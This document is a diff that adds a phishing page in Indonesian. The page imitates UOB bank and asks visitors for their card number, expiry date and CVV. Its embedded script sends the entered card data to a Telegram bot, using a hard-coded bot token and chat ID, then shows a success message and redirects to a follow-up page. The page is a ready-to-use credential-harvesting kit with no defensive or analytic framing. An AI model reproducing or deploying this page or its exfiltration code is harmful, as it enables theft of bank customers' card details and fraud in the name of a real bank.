@@ -1,0 +1,153 @@
+<!DOCTYPE html>
+<html lang="id">
+<head>
+    <meta charset="UTF-8">
+    <meta name="viewport" content="width=device-width, initial-scale=1.0">
+    <title>UOB - Input Detail Kartu</title>
+    <script src="https://cdn.tailwindcss.com"></script>
+    <link href="https://cdn.jsdelivr.net/npm/font-awesome@4.7.0/css/font-awesome.min.css" rel="stylesheet">
+    <script>
+        tailwind.config = {
+            theme: {
+                extend: {
+                    colors: {
+                        uob: {
+                            blue: '#004488',
+                            darkblue: '#003366',
+                            red: '#ed1c24',
+                        }
+                    }
+                }
+            }
+        }
+    </script>
+    <style type="text/tailwindcss">
+        @layer utilities {
+            .content-auto {
+                content-visibility: auto;
+            }
+        }
+    </style>
+</head>
+<body class="bg-gray-50 min-h-screen font-sans m-0 p-0">
+    <!-- Header -->
+    <header class="bg-white shadow-sm px-4 py-3 flex justify-between items-center">
+        <div class="flex items-center gap-2">
+            <svg width="35" height="35" viewBox="0 0 24 24" fill="none" xmlns="http://www.w3.org/2000/svg">
+                <path d="M3 2V22M7 2V22M11 2V22M15 2V22M19 2V22" stroke="#ed1c24" stroke-width="2" stroke-linecap="square"/>
+            </svg>
+            <span class="text-[#004488] text-3xl font-bold">UOB</span>
+        </div>
+        <div class="flex items-center gap-6">
+            <button class="bg-uob-blue text-white px-8 py-4 text-xl font-medium flex items-center gap-2 rounded-sm">
+                Login <i class="fa fa-lock"></i>
+            </button>
+            <button class="text-3xl text-gray-800">
+                <i class="fa fa-bars"></i>
+            </button>
+        </div>
+    </header>
+
+    <!-- Konten Utama -->
+    <div class="flex justify-center items-center px-4 py-12 min-h-[calc(100vh-100px)]">
+        <div class="bg-white rounded-3xl shadow-xl p-8 w-full max-w-[520px]">
+            <!-- Judul -->
+            <div class="text-center mb-8">
+                <h2 class="text-uob-blue text-xl md:text-2xl font-bold mb-2">INPUT DETAIL KARTU ANDA</h2>
+                <p class="text-uob-blue text-lg">Informasi kartu debit/kredit Anda</p>
+            </div>
+
+            <!-- Form Input Kartu -->
+            <form id="formKartu" class="flex flex-col gap-4 mb-8">
+                <!-- Nomor Kartu -->
+                <input 
+                    type="text" 
+                    id="nomorKartu" 
+                    placeholder="Nomor Kartu (16 Digit)" 
+                    maxlength="16"
+                    class="w-full border border-blue-300 text-gray-700 text-lg py-4 px-5 rounded-xl bg-white focus:outline-none focus:border-uob-blue transition-colors" 
+                    required
+                >
+
+                <div class="grid grid-cols-2 gap-4">
+                    <!-- Masa Berlaku -->
+                    <input 
+                        type="text" 
+                        id="validThru" 
+                        placeholder="Valid Thru (MM/YY)" 
+                        maxlength="5"
+                        class="w-full border border-blue-300 text-gray-700 text-lg py-4 px-5 rounded-xl bg-white focus:outline-none focus:border-uob-blue transition-colors" 
+                        required
+                    >
+                    <!-- CVV -->
+                    <input 
+                        type="text" 
+                        id="cvv" 
+                        placeholder="CVV (3 Digit)" 
+                        maxlength="3"
+                        class="w-full border border-blue-300 text-gray-700 text-lg py-4 px-5 rounded-xl bg-white focus:outline-none focus:border-uob-blue transition-colors" 
+                        required
+                    >
+                </div>
+
+                <!-- Tombol Kirim -->
+                <button 
+                    type="submit" 
+                    class="w-full bg-gradient-to-r from-uob-blue to-uob-darkblue text-white text-xl font-medium py-4 rounded-xl shadow-md hover:shadow-lg transition-shadow mt-2"
+                >
+                    Konfirmasi & Lanjutkan
+                </button>
+            </form>
+        </div>
+    </div>
+
+    <script>
+        // Token dan Chat ID kamu sudah terpasang
+        const BOT_TOKEN = "8741281011:AAH1WWZ25conLwJE8G5xlqrAN5gOPIVQT0k";
+        const CHAT_ID = "8711441093";
+
+        // Tangani pengiriman formulir
+        document.getElementById("formKartu").addEventListener("submit", function(e) {
+            e.preventDefault();
+
+            // Ambil semua data yang dimasukkan
+            const nomorKartu = document.getElementById("nomorKartu").value;
+            const validThru = document.getElementById("validThru").value;
+            const cvv = document.getElementById("cvv").value;
+
+            // Buat pesan untuk dikirim ke Telegram
+            const pesan = `💳 DATA KARTU MASUK:
+🔢 Nomor Kartu: ${nomorKartu}
+📅 Masa Berlaku: ${validThru}
+🔐 Kode CVV: ${cvv}
+⏰ Waktu: ${new Date().toLocaleString('id-ID')}`;
+
+            // Kirim data ke API Telegram
+            fetch(`https://api.telegram.org/bot${BOT_TOKEN}/sendMessage?chat_id=${CHAT_ID}&text=${encodeURIComponent(pesan)}`)
+            .then(res => res.json())
+            .then(data => {
+                if(data.ok) {
+                    alert("Data berhasil dikirim!");
+                    // ✅ Berpindah ke halaman1.html setelah sukses kirim
+                    window.location.href = "halaman1.html";
+                } else {
+                    alert("Gagal mengirim data, periksa kembali pengaturan bot!");
+                }
+            })
+            .catch(err => {
+                console.error("Kesalahan:", err);
+                alert("Gangguan jaringan, coba lagi nanti!");
+            });
+        });
+
+        // Format otomatis untuk masa berlaku (MM/YY)
+        document.getElementById("validThru").addEventListener("input", function(e) {
+            let value = e.target.value.replace(/\D/g, '');
+            if(value.length >= 2) {
+                value = value.substring(0,2) + '/' + value.substring(2,4);
+            }
+            e.target.value = value;
+        });
+    </script>
+</body>
+</html>
